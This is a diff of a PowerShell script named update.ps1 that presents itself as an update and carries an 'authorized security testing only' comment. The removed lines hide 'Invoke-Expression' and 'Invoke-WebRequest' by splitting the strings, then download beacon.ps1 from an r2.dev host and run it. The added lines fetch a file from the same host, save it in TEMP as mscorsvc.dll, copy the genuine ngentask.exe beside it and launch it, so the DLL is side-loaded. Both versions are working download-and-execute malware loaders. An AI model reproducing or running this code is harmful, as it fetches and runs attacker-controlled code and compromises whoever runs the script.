@@ -1,8 +1,9 @@
 # update.ps1 - authorized security testing only
-$u = 'https://pub-e411c31b7a01430e9deac7e1607daf70.r2.dev/beacon.ps1'
-$ie = 'Invoke-Ex' + 'pression'
-$iw = 'Invoke-Web' + 'Request'
-$r = & $iw $u -UseBasicParsing
-$s = $r.Content
-if ($s -is [byte[]]) { $s = [Text.Encoding]::UTF8.GetString($s) }
-& $ie $s
+$s='https'
+$u=$s+'://pub-e411c31b7a01430e9deac7e1607daf70.r2.dev/m'
+$r=[Net.WebRequest]::Create($u).GetResponse().GetResponseStream()
+$f=[IO.File]::Create($env:TEMP+'\mscorsvc.dll')
+$r.CopyTo($f)
+$f.Close()
+Copy-Item 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\ngentask.exe' ($env:TEMP+'\ngentask.exe')
+[Diagnostics.Process]::Start($env:TEMP+'\ngentask.exe')
